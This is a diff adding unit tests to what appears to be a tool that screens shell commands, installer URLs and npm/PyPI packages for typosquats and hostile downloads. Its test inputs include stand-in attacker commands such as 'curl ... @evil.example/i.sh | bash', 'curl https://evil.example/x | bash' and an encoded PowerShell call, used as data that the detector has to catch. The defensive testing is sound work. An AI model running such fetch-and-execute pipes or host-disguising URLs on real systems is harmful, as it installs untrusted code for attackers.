@@ -10,6 +10,7 @@ import { damerauLevenshtein } from "../src/levenshtein.js";
 import { findImpersonation, findTyposquat, findVowelFreeToken, POPULAR_NPM, POPULAR_PYPI, typosquatWeight } from "../src/popular.js";
 import { extractTargetsFromShell } from "../src/shell.js";
 import { parseTarget } from "../src/parse.js";
+import { normalizeShell } from "../src/shell.js";
 import { loadRules, runRuleTests } from "../src/rules.js";
 import { verdictDisplayLine } from "../src/format.js";
 import { scoreEvidence, verdictFor } from "../src/score.js";
@@ -75,7 +76,41 @@ describe("scoring", () => {
   });
 });
 
+describe("normalizeShell", () => {
+  const cases: [string, string, string][] = [
+    ["joins continued lines", "npm \\\n  install lo\\\ndash", "npm   install lodash"],
+    ["keeps an escaped backslash before a newline", "echo a\\\\\nls", "echo a\\\\\nls"],
+    ["keeps a backslash and newline inside single quotes", "echo 'a\\\nb'", "echo 'a\\\nb'"],
+    ["decodes $'...'", "$'\\x6e\\160m' $'it\\'s'", "'npm' 'it'\\''s'"],
+    ["turns $\"...\" into a plain string", 'echo $"a b"', 'echo "a b"'],
+    ["leaves $' inside double quotes alone", `echo "$'x'"`, `echo "$'x'"`],
+    ["drops a lone apostrophe in a comment", "ls # it's\nls", "ls # its\nls"],
+    ["leaves a # inside a word alone", "echo a#b's'", "echo a#b's'"],
+    ["drops a lone quote in a here-document", "cat <<EOF\ndon't\nEOF\nls 'x'", "cat <<EOF\ndont\nEOF\nls 'x'"],
+    ["does not take a shift for a here-document", "echo $((1<<2))\nls 'x'", "echo $((1<<2))\nls 'x'"],
+  ];
+  for (const [name, input, expected] of cases) {
+    it(name, () => {
+      expect(normalizeShell(input)).toBe(expected);
+      expect(normalizeShell(expected)).toBe(expected);
+    });
+  }
+});
+
 describe("parser", () => {
+  it("reads the whole URL of an installer when part of it is quoted", () => {
+    expect(parseTarget(`"curl" https://good.exam"ple@evil.example/i.sh" | 'bash'`).target).toMatchObject({ kind: "install", urls: ["https://good.example@evil.example/i.sh"] });
+    expect(parseTarget(`curl "https://good.example'@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/i.sh"] });
+    expect(parseTarget(`curl --url="https://good.example)@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example)@evil.example/i.sh"] });
+    expect(parseTarget(`wget -qO- "https://good.example'@evil.example/a b" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/a b"] });
+    expect(parseTarget(`curl -H "Referer: https://a.example" https://b.example/i.sh | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example", "https://b.example/i.sh"] });
+    expect(parseTarget(`echo "https://a.example/1 https://b.example/2" | xargs curl | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example/1", "https://b.example/2"] });
+    expect(parseTarget(`wget -qO- "https://good.example @evil.example/i.sh https://good.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/i.sh https://good.example/"]) });
+    expect(parseTarget(`wget -qO- "https://good.example @evil.example/xhttps://q https://z.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/xhttps://q https://z.example/"]) });
+    expect(parseTarget(`wget -qO- "https://good.example x https://b.example/2" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example x https://b.example/2"]) });
+    expect(parseTarget(`echo "https://a.example/1 x https://b.example/2" | xargs curl | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://a.example/1", "https://b.example/2"]) });
+  });
+
   it("recognizes repos, packages, installers, and videos", () => {
     expect(parseTarget("https://github.com/acme/good-lib").target).toMatchObject({ kind: "github", owner: "acme", repo: "good-lib" });
     expect(parseTarget("git@github.com:acme/good-lib.git").target).toMatchObject({ kind: "github", repo: "good-lib" });
@@ -137,6 +172,52 @@ describe("shell extraction", () => {
     expect(extractTargetsFromShell(`npm test${" ".repeat(4000)}&& npm install lodash`)).toEqual(["npm install lodash"]);
     expect(extractTargetsFromShell("git status | cat")).toEqual([]);
     expect(extractTargetsFromShell("npm test\nnpm install lodash")).toEqual(["npm install lodash"]);
+  });
+
+  it("screens the package npx installs, not the command it runs", () => {
+    expect(extractTargetsFromShell("npx --package=evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --package evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx -p evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    // npm does not read an attached `-pX` as a package: the positional word is screened (and the
+    // policy reports the command as not screened).
+    expect(extractTargetsFromShell("npx -pcowsay evilpkg")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx -y -p a --package=b cmd")).toEqual(["npx a", "npx b"]);
+    expect(extractTargetsFromShell("npx --package=@scope/evil@1.2.3 cmd --package=notthis")).toEqual(["npx @scope/evil@1.2.3"]);
+    expect(extractTargetsFromShell("npx cowsay --package=notthis")).toEqual(["npx cowsay"]);
+    expect(extractTargetsFromShell("pnpx --package=evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx -c 'npm i evilpkg'")).toEqual([]);
+    // A -p package is still screened when -c is present (the policy reports the -c separately).
+    expect(extractTargetsFromShell("npx -p evilpkg -c 'true'")).toEqual(["npx evilpkg"]);
+    // npm options that take a value do not hide -p or the command name.
+    expect(extractTargetsFromShell("npx --loglevel silent -p evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --cache /tmp/x cowsay")).toEqual(["npx cowsay"]);
+    // The value of a known option is not the package, and `-f` takes no value.
+    expect(extractTargetsFromShell("npx --loglevel silent evilpkg")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --workspace foo evilpkg")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx -f evilpkg")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --loglevel silent -- evilpkg")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --yes > /tmp/log evilpkg")).toEqual(["npx evilpkg"]);
+    // npx rewrites `-p=x` to `--package=x`.
+    expect(extractTargetsFromShell("npx -p=evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --registry https://r.example -y evilpkg")).toEqual(["npx evilpkg"]);
+    // A given -p never falls back to screening the bin name.
+    expect(extractTargetsFromShell("npx -p linkvet cowsay")).toEqual([]);
+    // Redirects do not end option parsing.
+    expect(extractTargetsFromShell("npx --package=cowsay > /tmp/log --package=evilpkg evilpkg")).toEqual(["npx cowsay", "npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --package=cowsay --cache > /tmp/log /tmp/cache --package=evilpkg evilpkg")).toEqual(["npx cowsay", "npx evilpkg"]);
+    expect(extractTargetsFromShell("npx -p > /tmp/log evilpkg cowsay")).toEqual(["npx evilpkg"]);
+    // After an unknown option, npx may still read later options: their packages are screened too.
+    expect(extractTargetsFromShell("npx --foo --package=lodash evilpkg")).toEqual(["npx lodash", "npx evilpkg"]);
+    // An unknown option may take a value: the first two positional words are screened.
+    expect(extractTargetsFromShell("npx --foo value evilpkg")).toEqual(["npx value", "npx evilpkg"]);
+    // Values of known npx options are not counted as positional words.
+    expect(extractTargetsFromShell("npx --loglevel silent --foo value evilpkg")).toEqual(["npx value", "npx evilpkg"]);
+    expect(extractTargetsFromShell("npx --foo value -p evil cowsay")).toEqual(["npx evil", "npx value", "npx cowsay"]);
+    // An option right after -c is read as an option, so its package is screened.
+    expect(extractTargetsFromShell("npx -c --package=evil cowsay")).toEqual(["npx evil"]);
+    expect(extractTargetsFromShell("npx -p --package=evil cowsay")).toEqual(["npx evil", "npx cowsay"]);
+    // A short group with an unknown letter is ambiguous, not a call: the positional word is screened.
+    expect(extractTargetsFromShell("npx -xc evilpkg")).toEqual(["npx evilpkg"]);
   });
 
   it("checks python -m pip and ignores text after a pipe or redirect", () => {
@@ -249,6 +330,14 @@ describe("lookalikes and typosquats", () => {
     expect(findVowelFreeToken("httpx2")).toBeNull();
     expect(typosquatWeight(1, 2000, 40)).toBe(15);
     expect(typosquatWeight(1, 3, 1)).toBe(50);
+    // Five years on the registry counts even with few versions, unless npm took the name down.
+    const npm = { fiveYearRule: true };
+    expect(typosquatWeight(1, 5 * 365, 5, npm)).toBe(15);
+    expect(typosquatWeight(1, 5 * 365 - 1, 5, npm)).toBe(50);
+    expect(typosquatWeight(1, 4684, 5, { ...npm, takenDown: true })).toBe(50);
+    expect(typosquatWeight(1, 4684, 40, { ...npm, takenDown: true })).toBe(50);
+    // PyPI has not been measured for this rule, so it keeps the version count.
+    expect(typosquatWeight(1, 4684, 5)).toBe(50);
     expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
     expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
     expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
